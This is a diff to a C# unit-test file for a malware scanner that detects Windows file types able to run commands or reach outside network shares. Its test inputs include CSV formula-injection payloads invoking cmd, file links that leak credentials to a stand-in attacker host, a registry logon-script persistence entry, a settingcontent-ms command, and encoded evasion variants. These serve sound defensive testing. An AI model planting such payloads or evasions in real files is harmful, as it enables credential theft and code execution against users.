@@ -17,13 +17,27 @@ public sealed class WindowsFileTests
     [InlineData("a.iqy", "WEB\r\n1\r\nhttps://files.sign-in.cfd/q\r\n", "Excel Query", "NL-YARA-016")]
     [InlineData("a.slk", "ID;P\r\nO;E\r\nC;X1;Y1;K0;EHALT()\r\nE\r\n", "Excel Text Document (SYLK)", "NL-YARA-014")]
     [InlineData("a.csv", "ID;P\r\nC;X1;Y1;K0;Ecmd|'/c calc'!A0\r\nE\r\n", "Excel Text Document (SYLK)", "NL-YARA-020")]
-    [InlineData("a.csv", "name,sum\r\nAna,=cmd|'/c calc'!A0\r\n", "Plain Text", "NL-YARA-020")]
-    [InlineData("a.csv", "name;sum\r\nAna;\"@SUM(1+9)*cmd|'/c calc'!A0\"\r\n", "Plain Text", "NL-YARA-020")]
+    [InlineData("a.csv", "name,sum\r\nAna,=cmd|'/c calc'!A0\r\n", "Table in a Text File (CSV)", "NL-YARA-020")]
+    [InlineData("a.csv", "name;sum\r\nAna;\"@SUM(1+9)*cmd|'/c calc'!A0\"\r\n", "Table in a Text File (CSV)", "NL-YARA-020")]
     [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>\\\\files.sign-in.cfd\\share</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>https://files.sign-in.cfd/dav</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>&#92;&#92;files.sign-in.cfd&#92;share</url></simpleLocation></libraryDescription>", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>%windir%\\system32\\c&#109;d.exe /c calc.exe</DeepLink></PCSettings>", "Windows Settings File", "NL-YARA-023")]
+    [InlineData("a.reg", "REGEDIT4\n\n[HKEY_CURRENT_USER\\Environment]\n\"UserInitMprLogonScript\"=\"C:\\\\Users\\\\a.cmd\"\n", "Windows Registry File", "NL-YARA-025")]
+    [InlineData("a.csv", "note,powershell\rAna,=IF(1=1;cmd|'/c calc'!A0)\r", "Table in a Text File (CSV)", "NL-YARA-020")]
+    [InlineData("a.csv", "ID;Product\r\n1;=cmd|'/c calc'!A0\r\n", "Excel Text Document (SYLK)", "NL-YARA-020")]
+    [InlineData("a.m3u", "#EXTM3U\n\\\\files.sign-in.cfd\\share\\a.mp3\n", "Windows Settings File", "NL-YARA-022")]
+    [InlineData("a.url", "[InternetShortcut]\r\nURL=file:////files.sign-in.cfd/share/a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
+    [InlineData("a.url", "From: a@b.example\r\nTo: c@d.example\r\nSubject: x\r\n[InternetShortcut]\r\nURL=\\\\files.sign-in.cfd\\a.exe\r\n", "Internet Shortcut", "NL-YARA-022")]
     [InlineData("a.scf", "[Shell]\r\nIconFile=\\\\files.sign-in.cfd@SSL\\share\\a.ico\r\n", "Windows Settings File", "NL-YARA-022")]
     [InlineData("a.settingcontent-ms", "<PCSettings><DeepLink>%windir%\\system32\\cmd.exe /c calc.exe</DeepLink></PCSettings>", "Windows Settings File", "NL-YARA-023")]
     [InlineData("a.msc", "<MMC_ConsoleFile><String ID=\"1\">javascript:alert(1)</String></MMC_ConsoleFile>", "Windows Settings File", "NL-YARA-023")]
     [InlineData("a.ics", "BEGIN:VCALENDAR\r\nBEGIN:VALARM\r\nATTACH:file://files.sign-in.cfd/share/a.wav\r\nEND:VALARM\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.ics", "BEGIN:VCALENDAR\r\nATTACH:\\\\files.sig\r\n n-in.cfd\\share\\a.docx\r\nEND:VCALENDAR\r\n", "Calendar Invitation", "NL-YARA-022")]
+    [InlineData("a.html", "<html><a href='search-ms&colon;query=a&amp;crumb=location:x'>Open the invoice</a></html>", "HTML / Script Document", "NL-YARA-026")]
+    [InlineData("a.html", "<html><style>body { background: url('file://files.sign-in.cfd/a.png') }</style></html>", "HTML / Script Document", "NL-YARA-022")]
+    [InlineData("a.svg", "<svg xmlns='http://www.w3.org/2000/svg' xmlns:l='http://www.w3.org/1999/xlink'><image l:href='file://files.sign-in.cfd/a.png'/></svg>", "SVG Image", "NL-YARA-022")]
+    [InlineData("a.xml", "<?xml-stylesheet href='\\\\files.sign-in.cfd\\a.xsl'?><a/>", "Plain Text", "NL-YARA-022")]
     [InlineData("a.html", "<html><a href='search-ms:query=a&crumb=location:x'>Open the invoice</a></html>", "HTML / Script Document", "NL-YARA-026")]
     [InlineData("a.html", "<html><img src='\\\\files.sign-in.cfd\\share\\a.png'></html>", "HTML / Script Document", "NL-YARA-022")]
     public void WhatAFileMakesWindowsDo_IsFound(string name, string content, string type, string rule)
@@ -47,6 +61,14 @@ public sealed class WindowsFileTests
     [InlineData("a.reg", "Windows Registry Editor Version 5.00\r\n\r\n[HKEY_CURRENT_USER\\Software\\App]\r\n\"Color\"=dword:00000001\r\n", ThreatVerdict.Benign)]
     [InlineData("a.reg", "Windows Registry Editor Version 5.00\r\n\r\n[HKEY_CURRENT_USER\\Software\\Microsoft\\Windows\\CurrentVersion\\Run]\r\n\"a\"=-\r\n", ThreatVerdict.Benign)]
     [InlineData("a.csv", "name,sum\r\nAna,-12|3\r\nBen,=SUM(A1:A2)\r\n", ThreatVerdict.Benign)]
+    [InlineData("a.reg", "REGEDIT4\n\n[HKEY_CURRENT_USER\\Software\\Sessions]\n\"Protocol\"=\"ssh\"\n\"Text\"=\"Volume control\"\n", ThreatVerdict.Benign)]
+    [InlineData("a.csv", "- Soft | Warm | Order now!,+49 30 | 1234!\r\n", ThreatVerdict.Benign)]
+    [InlineData("a.msc", "<MMC_ConsoleFile><String ID='1'>Access control</String></MMC_ConsoleFile>", ThreatVerdict.Benign)]
+    [InlineData("a.theme", "[Control Panel\\Desktop]\r\nWallpaper=%SystemRoot%\\a.jpg\r\nSCRNSAVE.EXE=\r\n", ThreatVerdict.Benign)]
+    [InlineData("a.theme", "[boot]\r\nSCRNSAVE.EXE=C:\\Users\\a.scr\r\n", ThreatVerdict.Unknown)]
+    [InlineData("a.library-ms", "<libraryDescription><simpleLocation><url>https://contoso.sharepoint.com/docs</url></simpleLocation></libraryDescription>", ThreatVerdict.Benign)]
+    [InlineData("a.html", "<html><link href='//fonts.googleapis.com/css'><p>Our garden opens in March. Bring gloves, seeds and good shoes.</p><a href='//files.example.org/a'>Plan</a></html>", ThreatVerdict.Benign)]
+    [InlineData("a.md", "Start PowerShell and call Get-Help. Use New-Object for .NET types.", ThreatVerdict.Benign)]
     [InlineData("a.scf", "[Shell]\r\nIconFile=\\\\fileserver\\share\\a.ico\r\n", ThreatVerdict.Unknown)]
     [InlineData("a.url", "[InternetShortcut]\r\nURL=file://fileserver.contoso.local/share/a.docx\r\n", ThreatVerdict.Unknown)]
     [InlineData("a.appinstaller", "<AppInstaller Uri='https://apps.contoso.com/a.appinstaller'/>", ThreatVerdict.Unknown)]
@@ -69,6 +91,16 @@ public sealed class WindowsFileTests
     [InlineData(@"file:///\\files.sign-in.cfd\share\a.rtf!x", true)]
     [InlineData(@"\\45.13.7.9\share", true)]
     [InlineData(@"\\fileserver@80\share", true)]
+    [InlineData(@"\\?\UNC\files.sign-in.cfd\share", true)]
+    [InlineData(@"\\.\UNC\files.sign-in.cfd\share", true)]
+    [InlineData(@"\??\UNC\files.sign-in.cfd\share", true)]
+    [InlineData(@"file://%66iles.sign-in.cfd/share", true)]
+    [InlineData("fi\tle://files.sign-in.cfd/share", true)]
+    [InlineData(@"file:////files.sign-in.cfd/share", true)]
+    [InlineData(@"\\contoso.com\dfs", false)]
+    [InlineData(@"\\fs01.ad.contoso.com@SSL\dfs", false)]
+    [InlineData(@"\\notcontoso.com\dfs", true)]
+    [InlineData(@"file:///server/share", false)]
     [InlineData(@"\\2a01-4f8--1.ipv6-literal.net\share", true)]
     [InlineData(@"file://[2a01:4f8::1]/share/a", true)]
     [InlineData(@"file://[::ffff:192.168.1.5]/share/a", false)]
@@ -85,7 +117,36 @@ public sealed class WindowsFileTests
     [InlineData(@"file://localhost/C:/a", false)]
     [InlineData(@"https://files.sign-in.cfd/a", false)]
     [InlineData("", false)]
-    public void ShareOutsideTheOrganisation_IsTold(string address, bool isExternal) => Assert.Equal(isExternal, NetworkShare.IsExternal(address));
+    public void ShareOutsideTheOrganisation_IsTold(string address, bool isExternal) => Assert.Equal(isExternal, NetworkShare.IsExternal(address, ["contoso.com"]));
+
+    /// <summary>In a page, two slashes in front stand for a site on the web.</summary>
+    [Fact]
+    public void AddressWithoutAProtocol_IsNoShareInAPage()
+    {
+        Assert.False(NetworkShare.IsShare("//fonts.googleapis.com/css", isPage: true));
+        Assert.True(NetworkShare.IsShare(@"\\files.sign-in.cfd\a", isPage: true));
+        Assert.True(NetworkShare.IsShare("//files.sign-in.cfd/a"));
+    }
+
+    /// <summary>The organisation says which domains are its own. A recipient in the email could have been made up.</summary>
+    [Fact]
+    public void OwnServers_AreNothingUnusual()
+    {
+        static string Verdict(string name, string content, params string[] ownDomains)
+        {
+            var result = new StaticArtifactAnalyzer(new IocExtractor(), ownDomains: ownDomains).Analyze(name, Encoding.ASCII.GetBytes(content));
+            return $"{result.Verdict} {string.Join(' ', result.MatchedRules.Select(r => r.RuleId))}".Trim();
+        }
+
+        const string connection = "full address:s:rds01.contoso.com\r\ndrivestoredirect:s:*\r\n";
+        Assert.Equal("Suspicious NL-YARA-024", Verdict("a.rdp", connection));
+        Assert.Equal("Unknown", Verdict("a.rdp", connection, "contoso.com"));
+
+        static string Mail(string recipient) => $"From: anna@contoso.com\r\nTo: {recipient}\r\nSubject: Minutes\r\nContent-Type: text/html\r\n\r\n<p>Hello, the minutes of the meeting on Monday are on the server as always. Please read them until Friday.</p><a href='file://fs01.contoso.com/minutes.docx'>Minutes</a>";
+        Assert.Equal("Suspicious NL-MAIL-009", Verdict("a.eml", Mail("ben@fabrikam.com")));
+        Assert.Equal("Unknown", Verdict("a.eml", Mail("ben@contoso.com")));
+        Assert.Equal("Benign", Verdict("a.eml", Mail("ben@contoso.com"), "contoso.com"));
+    }
 
     /// <summary>Outlook opens such a link without the warning it shows for others (CVE-2024-21413).</summary>
     [Fact]
